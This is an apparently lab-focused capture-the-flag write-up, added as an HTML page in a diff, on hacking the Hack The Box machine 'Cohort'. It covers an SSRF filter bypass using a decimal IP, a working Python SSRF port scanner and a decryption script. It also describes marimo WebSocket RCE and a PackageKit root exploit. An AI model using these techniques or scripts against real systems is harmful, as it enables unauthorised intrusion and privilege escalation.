@@ -1,0 +1,280 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Cohort - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Cohort, una máquina fácil de Hack The Box. Cómo interpretar las respuestas del validador de informes y entender los fallos de marimo y PackageKit.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css?v=3">
+<script type="module" src="js/journal.js?v=3"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Cohort</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-09-07" data-en="September 7, 2026">7 de septiembre de 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span data-en="5 min read">5 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty easy">Easy</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">SSRF</span>
+                <span class="writeup-tag">Virtual Hosts</span>
+                <span class="writeup-tag">WebSocket</span>
+                <span class="writeup-tag">RCE</span>
+                <span class="writeup-tag">marimo</span>
+                <span class="writeup-tag">PackageKit</span>
+                <span class="writeup-tag" data-en="Privilege escalation">Escalada de privilegios</span>
+              </div>
+            </div>
+
+            <img
+              src="assets/images/writeups/cohort/cohort.png"
+              alt="Cohort"
+              class="machine-logo"
+            />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <h2 id="inicio" data-en="Reconnaissance">Reconocimiento</h2>
+          <p><span data-en="Our initial ">Empezamos con un </span><code>nmap</code><span data-en=" scan identified SSH on port 22 and nginx on ports 80 and 443. The TLS certificate on port 443 lists "> de servicios: SSH en el 22 y nginx en el 80 y el 443. El certificado del 443 tiene </span><code>cohort.htb</code><span data-en=" as a Subject Alternative Name (SAN) and "> como SAN y </span><strong>Cohort Analytics</strong><span data-en=" as the organization. That gives us both the virtual host and the company name."> como organización, así que ya tenemos virtual host y nombre de la empresa.</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/01.png" alt="Salida de nmap con los puertos 22, 80 y 443 y el certificado de cohort.htb." width="976" height="627" loading="lazy" decoding="async"></figure>
+          <p><span data-en="We confirmed this with ">Lo confirmamos con </span><code>whatweb</code><span data-en=".">:</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/02.png" alt="Salida de whatweb con la redirección a cohort.htb y la portada 200." width="1920" height="222" loading="lazy" decoding="async"></figure>
+          <p><span data-en="The IP address returns a redirect (">La IP redirige (</span><code>301</code><span data-en=") to ">) a </span><code>https://cohort.htb/</code><span data-en=", which responds with ">, que responde </span><code>200</code><span data-en=". We used the domain name from then on.">. A partir de aquí apuntamos todo al dominio.</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/03.png" alt="Portada de Cohort Analytics con el botón Open Client Insights." width="1755" height="951" loading="lazy" decoding="async"></figure>
+          <p><span data-en="The homepage belongs to an analytics consultancy. The ">La portada es de una consultora analítica. El botón </span><strong>Open Client Insights</strong><span data-en=" button opens the form we’re interested in."> abre el formulario que nos interesa:</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/04.png" alt="Formulario de Client Insights con los campos de URL y formato." width="1213" height="597" loading="lazy" decoding="async"></figure>
+          <p><span data-en="Instead of uploading a file, we provide a ">No sube archivos: se le da una </span><strong>URL</strong><span data-en=" and the expected format. The server fetches the resource and displays a preview. Whenever a server retrieves resources on a user’s behalf, it’s worth considering the possibility of "> y un formato esperado, y el servidor descarga esa URL para enseñar una vista previa. Un servidor que pide recursos a petición nuestra es un candidato directo a </span><strong>SSRF</strong>.</p>
+          <h2 id="validacion" data-en="From a blocked request to the first response">Del bloqueo a la primera respuesta</h2>
+          <p><span data-en="Our first test used ">Primera prueba: </span><code>http://127.0.0.1</code><span data-en=". The validator rejected it with the message ">. El validador la rechaza con </span><em>Internal or loopback addresses are not permitted</em><span data-en=". The filter recognized the local address in this form.">: el filtro detecta la dirección local escrita tal cual.</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/05.png" alt="El validador rechaza 127.0.0.1 por ser una dirección local." width="558" height="480" loading="lazy" decoding="async"></figure>
+          <p>Segunda prueba: la misma dirección como entero decimal, <code>2130706433</code>. El filtro compara el texto de la URL, no la IP resultante, así que no la reconoce como local; la petición llega igual a <code>127.0.0.1</code> y responde <code>Reachable. HTTP 200</code>.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/06.png" alt="Reachable. HTTP 200 al pedir la dirección 2130706433." width="550" height="610" loading="lazy" decoding="async"></figure>
+          <p><span data-en="The preview shows ">La vista previa muestra </span><code>Loading Cohort Analytics</code><span data-en=". What matters here is that ">: lo importante no es que el destino esté accesible, es que </span><strong data-en="the server fetched the content for us">el servidor recuperó el contenido por nosotros</strong><span data-en=" and returned it to us. That’s SSRF in action."> y nos lo devuelve. Eso es la SSRF en acción.</span></p>
+          <h2 id="api" data-en="What a 405 tells us">Un 405 también nos dice algo</h2>
+          <p><span data-en="On port ">Ahora apuntamos a un puerto concreto, el </span><code>5000</code><span data-en=", the form said ">: el formulario dice </span><em>Reachable</em><span data-en=", but the response read "> pero el mensaje es </span><em>Method not allowed</em>.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/07.png" alt="Reachable. HTTP 405 en el puerto 5000 con Method not allowed." width="526" height="468" loading="lazy" decoding="async"></figure>
+          <p><span data-en="Both messages make sense. The service responded, but it didn’t accept the HTTP method used. The JSON response from ">No es contradictorio: el servicio existe y contesta, solo que no admite el método usado. Y en </span><code>/health</code><span data-en=" identified the service as "> devuelve un JSON que lo identifica como </span><code>cohort-insights</code>.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/08.png" alt="El endpoint /health identifica el servicio como cohort-insights." width="533" height="481" loading="lazy" decoding="async"></figure>
+          <h2 id="javascript" data-en="How the preview works">Cómo se construye la vista previa</h2>
+          <p><span data-en="Why did the form show a green indicator for a ">¿Por qué el formulario pintaba en verde un </span><code>405</code><span data-en=" response? The answer was in the client-side code. The HTML loads ">? La respuesta estaba en el cliente: el HTML carga </span><code>app.js</code>.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/09.png" alt="Etiqueta script que carga app.js." width="346" height="46" loading="lazy" decoding="async"></figure>
+          <p><span data-en="We downloaded the file.">Lo descargamos:</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/10.png" alt="Código ofuscado de app.js." width="1908" height="218" loading="lazy" decoding="async"></figure>
+          <p><span data-en="The JavaScript was obfuscated. Formatting it made the functions easier to read, but some of the content was still encrypted with ">Estaba ofuscado. Al formatearlo se distinguen las funciones, pero parte del contenido seguía cifrado con </span><strong>AES-GCM</strong><span data-en=". The key and initialization vector (IV) were both embedded in the JavaScript. The following Python script decrypts the content.">, con la clave y el IV embebidos en el propio JS. Este script en Python lo descifra:</span></p>
+          <pre data-language="python"><code>import base64
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+
+def decrypt_aes_gcm(key_b64, iv_b64, ciphertext_b64):
+    # Decodificar de Base64
+    key = base64.b64decode(key_b64)
+    iv = base64.b64decode(iv_b64)
+    ciphertext = base64.b64decode(ciphertext_b64)
+    
+    # Crear instancia AES-GCM
+    aesgcm = AESGCM(key)
+    
+    # Descifrar (AES-GCM incluye el tag al final)
+    plaintext = aesgcm.decrypt(iv, ciphertext, None)
+    
+    return plaintext.decode(&#x27;utf-8&#x27;, errors=&#x27;ignore&#x27;)
+
+# Datos del script
+key_b64 = &quot;NnB02s8+X30K3WtHOjWy4qXJ2F2ihnnSImL6X4GRyZQ=&quot;
+iv_b64 = &quot;fSc+LTJkAMJgRJbQ&quot;
+
+# Aquí pones tu texto base64
+ciphertext_b64 = &quot;&quot;&quot;EL contenido en base64&quot;&quot;&quot;
+
+try:
+    resultado = decrypt_aes_gcm(key_b64, iv_b64, ciphertext_b64)
+    print(&quot;=== CÓDIGO DESCIFRADO ===\n&quot;)
+    print(resultado)
+    
+    # Guardar en archivo
+    with open(&quot;codigo_descifrado.js&quot;, &quot;w&quot;, encoding=&quot;utf-8&quot;) as f:
+        f.write(resultado)
+    print(&quot;\n✅ Guardado en &#x27;codigo_descifrado.js&#x27;&quot;)
+    
+except Exception as e:
+    print(f&quot;❌ Error: {e}&quot;)</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/11.png" alt="Parte del JavaScript ofuscado ya formateado." width="1220" height="747" loading="lazy" decoding="async"></figure>
+          <p><span data-en="The decrypted code explains the green indicator. It depends on ">Con el código descifrado se entiende todo: el mensaje verde depende de </span><code>j.ok</code><span data-en=", which only tells us whether validation succeeded. The form displays the destination’s actual HTTP status separately using ">, que solo indica que la validación pasó. El estado HTTP real del destino se pinta aparte con </span><code>j.fetched_status</code><span data-en=". That’s why both ">, por eso un </span><code>405</code><span data-en=" and "> y un </span><code>200</code><span data-en=" could appear in green."> podían salir en verde a la vez.</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/12.png" alt="Código descifrado del formulario: el verde depende de j.ok." width="1601" height="970" loading="lazy" decoding="async"></figure>
+          <p><span data-en="The same code also calls an API under ">El mismo código también llama a una API bajo </span><code>/api</code><span data-en=".">:</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/13.png" alt="La API /api/validate responde Method not allowed." width="581" height="130" loading="lazy" decoding="async"></figure>
+          <p><span data-en="A request to the API root returned the same message as before, ">Al pedirle la raíz responde igual que antes, </span><em>Method not allowed</em><span data-en=". That suggested it might be the same service we saw on port ">, lo que encaja con que sea el mismo servicio del puerto </span><code>5000</code><span data-en=". We found no other endpoints, so we changed tack.">. Enumerar endpoints no dio nada, así que cambiamos de enfoque.</span></p>
+          <h2 id="marimo" data-en="The analysts’ workspace">El espacio de trabajo de los analistas</h2>
+          <p>La SSRF permite hacer peticiones desde el propio servidor, así que la usamos para escanear los puertos internos de <code>127.0.0.1</code>. El script prueba cada puerto a través del validador y decide si está abierto según el error que recibe:</p>
+          <pre data-language="python"><code>import requests
+import json
+from concurrent.futures import ThreadPoolExecutor, as_completed
+import time
+import sys
+
+TARGET = &quot;https://cohort.htb&quot;
+API_ENDPOINT = &quot;/api/validate&quot;
+FORMAT = &quot;json&quot;
+
+INTERNAL_IPS = [&quot;127.0.0.1&quot;]
+PORTS = list(range(1, 65536))
+completed = 0
+total_ports = len(PORTS)
+
+def ip_to_decimal(ip):
+    parts = ip.split(&#x27;.&#x27;)
+    decimal = 0
+    for part in parts:
+        decimal = (decimal &lt;&lt; 8) + int(part)
+    return decimal
+
+def check_port(ip, port):
+    ip_decimal = ip_to_decimal(ip)
+    url = f&quot;http://{ip_decimal}:{port}/&quot;
+    payload = {&quot;url&quot;: url, &quot;format&quot;: FORMAT}
+    
+    try:
+        response = requests.post(f&quot;{TARGET}{API_ENDPOINT}&quot;, json=payload, headers={&quot;Content-Type&quot;: &quot;application/json&quot;}, verify=False, timeout=5)
+        if response.status_code == 200:
+            data = response.json()
+            if data.get(&quot;ok&quot;) == False:
+                error = data.get(&quot;message&quot;, &quot;&quot;)
+                if &quot;Connection refused&quot; in error or &quot;111&quot; in error:
+                    return {&quot;ip&quot;: ip, &quot;port&quot;: port, &quot;open&quot;: False}
+                else:
+                    return {&quot;ip&quot;: ip, &quot;port&quot;: port, &quot;open&quot;: True}
+            else:
+                return {&quot;ip&quot;: ip, &quot;port&quot;: port, &quot;open&quot;: True}
+    except:
+        return {&quot;ip&quot;: ip, &quot;port&quot;: port, &quot;open&quot;: False}
+    return {&quot;ip&quot;: ip, &quot;port&quot;: port, &quot;open&quot;: False}
+
+def scan_ip(ip, ports, max_workers=50):
+    global completed
+    print(f&quot;Escaneando {ip} ({ip_to_decimal(ip)})&quot;)
+    open_ports = []
+    chunk_size = 1000
+    chunks = [ports[i:i + chunk_size] for i in range(0, len(ports), chunk_size)]
+    
+    for chunk_idx, chunk in enumerate(chunks):
+        with ThreadPoolExecutor(max_workers=max_workers) as executor:
+            futures = {executor.submit(check_port, ip, port): port for port in chunk}
+            for future in as_completed(futures):
+                try:
+                    result = future.result(timeout=10)
+                    completed += 1
+                    if result[&quot;open&quot;]:
+                        open_ports.append(result)
+                        print(f&quot;Puerto abierto: {result[&#x27;port&#x27;]}&quot;)
+                except:
+                    completed += 1
+                
+                progress = (completed / total_ports) * 100
+                bar_length = 40
+                filled_length = int(bar_length * progress // 100)
+                bar = &#x27;#&#x27; * filled_length + &#x27;-&#x27; * (bar_length - filled_length)
+                print(f&quot;\rProgreso: |{bar}| {progress:.1f}% - {len(open_ports)} abiertos&quot;, end=&quot;&quot;)
+    
+    print(f&quot;\nCompletado - Puertos abiertos: {len(open_ports)}&quot;)
+    return open_ports
+
+def scan_all_ips(ips, ports, max_workers=50):
+    results = {}
+    for ip in ips:
+        open_ports = scan_ip(ip, ports, max_workers)
+        if open_ports:
+            results[ip] = open_ports
+    return results
+
+if __name__ == &quot;__main__&quot;:
+    print(f&quot;SSRF Scanner - {total_ports} puertos&quot;)
+    confirm = input(&quot;Escanea todos los puertos? (s/n): &quot;)
+    if confirm.lower() != &#x27;s&#x27;:
+        print(&quot;Cancelado&quot;)
+        sys.exit(0)
+    
+    start_time = time.time()
+    results = scan_all_ips(INTERNAL_IPS, PORTS, max_workers=50)
+    print(f&quot;Tiempo: {time.time() - start_time:.2f}s&quot;)
+    
+    if results:
+        for ip, open_ports in results.items():
+            print(f&quot;{ip} ({ip_to_decimal(ip)}):&quot;)
+            for p in open_ports:
+                print(f&quot;  {p[&#x27;port&#x27;]}&quot;)
+    else:
+        print(&quot;No se encontraron puertos abiertos&quot;)
+    
+    with open(&quot;resultados.json&quot;, &quot;w&quot;) as f:
+        json.dump(results, f, indent=2)</code></pre>
+          <p><span data-en="The results showed the ports we expected (22, 80, 443 and 5000), along with one we hadn’t seen before, ">Al dejarlo correr aparecen los puertos esperados (22, 80, 443, 5000) y uno nuevo, el </span><code>8888</code><span data-en=".">:</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/14.png" alt="El escáner SSRF encuentra abiertos 22, 80, 443, 5000 y 8888." width="936" height="230" loading="lazy" decoding="async"></figure>
+          <p>Apuntamos la SSRF al <code>8888</code>:</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/15.png" alt="El puerto 8888 responde con una página HTML." width="458" height="507" loading="lazy" decoding="async"></figure>
+          <p><span data-en="We expected NDJSON but got an HTML page. While looking into the application behind it, we came across ">Esperábamos NDJSON, pero devuelve una página HTML. Buscando qué corre ahí encontramos </span><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-39987">CVE-2026-39987</a><span data-en=". This vulnerability allowed remote code execution before authentication in ">: una RCE pre-autenticación en </span><strong>marimo</strong><span data-en=", a Python notebook environment, through its terminal WebSocket (">, un entorno de cuadernos de Python, a través del WebSocket de su terminal (</span><code>/terminal/ws</code>).</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/16.png" alt="Aviso de CVE-2026-39987 en el NVD." width="856" height="578" loading="lazy" decoding="async"></figure>
+          <p><span data-en="The installed version, ">Comprobamos la versión instalada: </span><code>0.20.4</code><span data-en=", was affected. The fix was released in version ">, afectada (se corrigió en la </span><code>0.23.0</code><span data-en=".">).</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/17.png" alt="La versión de marimo es la 0.20.4." width="500" height="457" loading="lazy" decoding="async"></figure>
+          <p><span data-en="The ">El endpoint </span><code>/status</code><span data-en=" endpoint clarified the architecture. "> aclara la arquitectura: </span><code>cohort-edge</code><span data-en=" is an nginx server that sits in front of several applications, including the public website, the API and the analysts’ notebooks."> es nginx delante de varias aplicaciones, entre ellas la web pública, la API y los cuadernos de los analistas.</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/18.png" alt="Respuesta /status de cohort-edge con nginx y sus upstreams." width="566" height="602" loading="lazy" decoding="async"></figure>
+          <p>Y el subdominio del cuaderno resuelve directo a <code>127.0.0.1</code>, sin necesidad de la SSRF:</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/19.png" alt="El vhost del cuaderno de marimo responde directamente." width="816" height="938" loading="lazy" decoding="async"></figure>
+          <p>La página pide token, pero el <strong>WebSocket</strong> de la terminal no valida identidad. Con <code>websocat</code> obtenemos una shell como <code>marimo</code>:</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/20.png" alt="websocat contra /terminal/ws: shell como marimo, uid 1000." width="1091" height="302" loading="lazy" decoding="async"></figure>
+          <p><span data-en="Our shell was running as ">Es </span><code>uid=1000 (marimo)</code><span data-en=", not root. One ">, no root. En el listado de procesos hay un </span><code>root</code><span data-en=" entry in the process list caught our eye, but it belonged to "> que llama la atención, pero es </span><strong>Sysmon</strong><span data-en=", the system monitor, rather than our shell.">, el monitor del sistema, no nuestra shell:</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/21.png" alt="Listado de procesos: sysmon se ejecuta como root." width="1157" height="53" loading="lazy" decoding="async"></figure>
+          <h2 id="privilegios" data-en="From marimo to root">De marimo a root</h2>
+          <p><span data-en="Next came privilege escalation. A local check flagged several potential kernel vulnerabilities, but a version match alone is only a lead.">Toca escalar. Un chequeo local de CVEs del kernel marca varias coincidencias, pero una coincidencia de versión es solo una pista:</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/22.png" alt="Coincidencias de CVEs del kernel en el informe local." width="1876" height="236" loading="lazy" decoding="async"></figure>
+          <p><span data-en="The finding for PackageKit looked promising. It was ">El de PackageKit se ve prometedor: es </span><a href="https://ubuntu.com/security/CVE-2026-41651">CVE-2026-41651</a><span data-en=", also known as ">, </span><em>Pack2TheRoot</em><span data-en=", and we could compare the installed version with the patched one.">, y podemos comparar la versión instalada con la parcheada.</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/23.png" alt="Comprobación de PackageKit para CVE-2026-41651 (Pack2TheRoot)." width="1278" height="135" loading="lazy" decoding="async"></figure>
+          <p>Encontramos un PoC en el <a href="https://github.com/shibaaa204/Pack2TheRoot/blob/main/exploit.py">repositorio</a>. Lo ejecutamos y crea un bash SUID como root:</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/24.png" alt="El exploit crea un bash SUID y whoami devuelve root." width="651" height="352" loading="lazy" decoding="async"></figure>
+          <p><span data-en="And with that, we’d solved Cohort.">Y con eso, Cohort resuelta:</span></p>
+          <figure class="writeup-image"><img src="assets/images/writeups/cohort/25.png" alt="Pantalla de Hack The Box confirmando la máquina resuelta." width="877" height="497" loading="lazy" decoding="async"></figure>
+        </div>
+  </article>
+</body>
+</html>
